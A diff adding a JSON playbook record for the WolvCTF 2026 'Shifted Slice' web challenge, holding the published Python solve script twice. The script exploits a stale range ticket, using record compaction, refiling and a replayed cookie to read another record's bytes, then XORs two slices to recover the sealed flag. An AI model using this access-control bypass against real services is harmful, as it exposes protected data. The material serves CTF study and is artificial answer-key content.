@@ -1,0 +1,163 @@
+{
+  "id": "wolvsec-wolvctf-2026-challenges-public-e22f23fb67a1",
+  "technique_id": "TECH-C5146871D97A4D8F",
+  "name": "solution",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "general",
+  "platform": "WolvCTF 2026 Challenges Public",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Reference solve for Shifted Slice using only the public HTTP API.",
+  "concept": "Reference solve for Shifted Slice using only the public HTTP API.",
+  "objective": "Use the documented solution script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "solution",
+    "web_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "WolvSec/WolvCTF-2026-Challenges-Public",
+    "url": "https://github.com/WolvSec/WolvCTF-2026-Challenges-Public/blob/e9527b7edfdb1bf93d1f9874d2d8a84be1b3de54/Web/Shifted%20Slice/solution/solve.py",
+    "author": "WolvSec",
+    "license": "not stated",
+    "path": "Web/Shifted Slice/solution/solve.py",
+    "commit": "e9527b7edfdb1bf93d1f9874d2d8a84be1b3de54",
+    "retrieved_at": "2026-11-27T06:48:59.237570+00:00",
+    "content_sha256": "9b0d887c81c9fdb037283cd6bae6a32dff35196e29feed2c4c2c8afba552f252",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "3591db45e28273e47f11d448401c8c915a75c005f5ed4ee70a9edcdc98b191f9",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/WolvSec/WolvCTF-2026-Challenges-Public/blob/e9527b7edfdb1bf93d1f9874d2d8a84be1b3de54/Web/Shifted%20Slice/solution/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/WolvSec/WolvCTF-2026-Challenges-Public/blob/e9527b7edfdb1bf93d1f9874d2d8a84be1b3de54/Web/Shifted%20Slice/solution/solve.py"
+  ],
+  "source_repository": "WolvSec/WolvCTF-2026-Challenges-Public",
+  "author": "WolvSec",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T06:48:59.237606+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "solution",
+      "web_exploitation",
+      "Python"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "Reference solve for Shifted Slice using only the public HTTP API.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "solution",
+      "action": "Run the documented solution script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n\"\"\"Reference solve for Shifted Slice using only the public HTTP API.\"\"\"\n\nimport copy\nimport json\nimport re\nimport sys\nfrom http.cookiejar import CookieJar, DefaultCookiePolicy\nfrom urllib.error import HTTPError\nfrom urllib.request import HTTPCookieProcessor, Request, build_opener\n\nFLAG = re.compile(rb\"wctf\\{[0-9a-f]{32}\\}\")\nSUFFIX = re.compile(rb\"\\{[0-9a-f]{32}\\}\")\n\ndef solve(base_url):\n    base = base_url.rstrip(\"/\")\n    cookies = CookieJar(policy=DefaultCookiePolicy(secure_protocols=(\"https\", \"http\")))\n    client = build_opener(HTTPCookieProcessor(cookies))\n\n    def request(method, path, body=None, headers=None, status=200):\n        data = None if body is None else json.dumps(body).encode(\"ascii\")\n        headers = dict(headers or {})\n        if data is not None:\n            headers[\"Content-Type\"] = \"application/json\"\n        req = Request(base + path, data=data, headers=headers, method=method)\n        try:\n            response = client.open(req, timeout=10)\n        except HTTPError as error:\n            response = error\n        with response:\n            actual, payload = response.status, response.read()\n        if actual != status:\n            raise RuntimeError(f\"{method} {path}: expected HTTP {status}, got {actual}\")\n        return payload\n\n    manifest = json.loads(request(\"GET\", \"/api/manifest\"))\n    keys = [record[\"key\"] for record in manifest[\"records\"]]\n    if keys != [\"m-sealed\", \"p-public\", \"z-owned\", \"zz-scratch\"]:\n        raise RuntimeError(\"unexpected initial bundle order\")\n    if manifest[\"total_bytes\"] != 304 or [r[\"bytes\"] for r in manifest[\"records\"]] != [64, 48, 64, 128]:\n        raise RuntimeError(\"unexpected initial frame layout\")\n\n    issued = json.loads(request(\"POST\", \"/api/tickets\", {\"key\": \"z-owned\"}))\n    if issued[\"revision\"] != manifest[\"revision\"]:\n        raise RuntimeError(\"the bundle changed while the ticket was issued\")\n    headers = {\"Authorization\": \"Bearer \" + issued[\"ticket\"], \"Range\": issued[\"range\"]}\n    pristine_cookie = copy.copy(next(iter(cookies)))\n\n    request(\"POST\", \"/api/records\", {\"key\": \"q-public\", \"text\": \"x\" * 40}, status=201)\n    request(\"POST\", \"/api/compact\", {})\n    known_layout = json.loads(request(\"GET\", \"/api/manifest\"))\n    if known_layout[\"total_bytes\"] != 304 or [r[\"key\"] for r in known_layout[\"records\"]] != [\"m-sealed\", \"p-public\", \"q-public\", \"z-owned\", \"zz-scratch\"]:\n        raise RuntimeError(\"the known public record did not move into the old owned slot\")\n    known_slice = request(\"GET\", \"/api/bundle\", headers=headers, status=206)\n\n    cookies.set_cookie(pristine_cookie)\n    request(\"POST\", \"/api/records\", {\"key\": \"a-public\", \"text\": \"x\" * 40}, status=201)\n    request(\"POST\", \"/api/refile\", {\"from\": \"p-public\", \"to\": \"b-public\"})\n    request(\"POST\", \"/api/compact\", {})\n    current = json.loads(request(\"GET\", \"/api/manifest\"))\n    if [record[\"key\"] for record in current[\"records\"]] != [\"a-public\", \"b-public\", \"m-sealed\", \"z-owned\", \"zz-scratch\"]:\n        raise RuntimeError(\"the sealed record did not move into the old owned slot\")\n    if current[\"total_bytes\"] != manifest[\"total_bytes\"]:\n        raise RuntimeError(\"the bundle size changed\")\n    if current[\"revision\"] == issued[\"revision\"]:\n        raise RuntimeError(\"the refile did not create a new bundle revision\")\n\n    sealed_slice = request(\"GET\", \"/api/bundle\", headers=headers, status=206)\n    if len(known_slice) != 64 or len(sealed_slice) != len(known_slice):\n        raise RuntimeError(\"the ticket did not return one complete record\")\n    for offset in range(len(known_slice) - 40 + 1):\n        recovered = bytes(a ^ b ^ ord(\"x\") for a, b in zip(known_slice[offset:offset + 40], sealed_slice[offset:offset + 40]))\n        match = SUFFIX.search(recovered)\n        if match is not None:\n            flag = b\"wctf\" + match.group()\n            if FLAG.fullmatch(flag):\n                return flag.decode(\"ascii\")\n    raise RuntimeError(\"the two stale slices did not recover the sealed flag\")\n\nif __name__ == \"__main__\":\n    print(solve(sys.argv[1] if len(sys.argv) > 1 else \"http://127.0.0.1:8080\"))",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "Reference solve for Shifted Slice using only the public HTTP API.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "solution",
+      "action": "Run the documented solution script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n\"\"\"Reference solve for Shifted Slice using only the public HTTP API.\"\"\"\n\nimport copy\nimport json\nimport re\nimport sys\nfrom http.cookiejar import CookieJar, DefaultCookiePolicy\nfrom urllib.error import HTTPError\nfrom urllib.request import HTTPCookieProcessor, Request, build_opener\n\nFLAG = re.compile(rb\"wctf\\{[0-9a-f]{32}\\}\")\nSUFFIX = re.compile(rb\"\\{[0-9a-f]{32}\\}\")\n\ndef solve(base_url):\n    base = base_url.rstrip(\"/\")\n    cookies = CookieJar(policy=DefaultCookiePolicy(secure_protocols=(\"https\", \"http\")))\n    client = build_opener(HTTPCookieProcessor(cookies))\n\n    def request(method, path, body=None, headers=None, status=200):\n        data = None if body is None else json.dumps(body).encode(\"ascii\")\n        headers = dict(headers or {})\n        if data is not None:\n            headers[\"Content-Type\"] = \"application/json\"\n        req = Request(base + path, data=data, headers=headers, method=method)\n        try:\n            response = client.open(req, timeout=10)\n        except HTTPError as error:\n            response = error\n        with response:\n            actual, payload = response.status, response.read()\n        if actual != status:\n            raise RuntimeError(f\"{method} {path}: expected HTTP {status}, got {actual}\")\n        return payload\n\n    manifest = json.loads(request(\"GET\", \"/api/manifest\"))\n    keys = [record[\"key\"] for record in manifest[\"records\"]]\n    if keys != [\"m-sealed\", \"p-public\", \"z-owned\", \"zz-scratch\"]:\n        raise RuntimeError(\"unexpected initial bundle order\")\n    if manifest[\"total_bytes\"] != 304 or [r[\"bytes\"] for r in manifest[\"records\"]] != [64, 48, 64, 128]:\n        raise RuntimeError(\"unexpected initial frame layout\")\n\n    issued = json.loads(request(\"POST\", \"/api/tickets\", {\"key\": \"z-owned\"}))\n    if issued[\"revision\"] != manifest[\"revision\"]:\n        raise RuntimeError(\"the bundle changed while the ticket was issued\")\n    headers = {\"Authorization\": \"Bearer \" + issued[\"ticket\"], \"Range\": issued[\"range\"]}\n    pristine_cookie = copy.copy(next(iter(cookies)))\n\n    request(\"POST\", \"/api/records\", {\"key\": \"q-public\", \"text\": \"x\" * 40}, status=201)\n    request(\"POST\", \"/api/compact\", {})\n    known_layout = json.loads(request(\"GET\", \"/api/manifest\"))\n    if known_layout[\"total_bytes\"] != 304 or [r[\"key\"] for r in known_layout[\"records\"]] != [\"m-sealed\", \"p-public\", \"q-public\", \"z-owned\", \"zz-scratch\"]:\n        raise RuntimeError(\"the known public record did not move into the old owned slot\")\n    known_slice = request(\"GET\", \"/api/bundle\", headers=headers, status=206)\n\n    cookies.set_cookie(pristine_cookie)\n    request(\"POST\", \"/api/records\", {\"key\": \"a-public\", \"text\": \"x\" * 40}, status=201)\n    request(\"POST\", \"/api/refile\", {\"from\": \"p-public\", \"to\": \"b-public\"})\n    request(\"POST\", \"/api/compact\", {})\n    current = json.loads(request(\"GET\", \"/api/manifest\"))\n    if [record[\"key\"] for record in current[\"records\"]] != [\"a-public\", \"b-public\", \"m-sealed\", \"z-owned\", \"zz-scratch\"]:\n        raise RuntimeError(\"the sealed record did not move into the old owned slot\")\n    if current[\"total_bytes\"] != manifest[\"total_bytes\"]:\n        raise RuntimeError(\"the bundle size changed\")\n    if current[\"revision\"] == issued[\"revision\"]:\n        raise RuntimeError(\"the refile did not create a new bundle revision\")\n\n    sealed_slice = request(\"GET\", \"/api/bundle\", headers=headers, status=206)\n    if len(known_slice) != 64 or len(sealed_slice) != len(known_slice):\n        raise RuntimeError(\"the ticket did not return one complete record\")\n    for offset in range(len(known_slice) - 40 + 1):\n        recovered = bytes(a ^ b ^ ord(\"x\") for a, b in zip(known_slice[offset:offset + 40], sealed_slice[offset:offset + 40]))\n        match = SUFFIX.search(recovered)\n        if match is not None:\n            flag = b\"wctf\" + match.group()\n            if FLAG.fullmatch(flag):\n                return flag.decode(\"ascii\")\n    raise RuntimeError(\"the two stale slices did not recover the sealed flag\")\n\nif __name__ == \"__main__\":\n    print(solve(sys.argv[1] if len(sys.argv) > 1 else \"http://127.0.0.1:8080\"))",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T06:49:00.456458+00:00",
+  "updated_at": "2026-11-27T06:49:00.456476+00:00"
+}
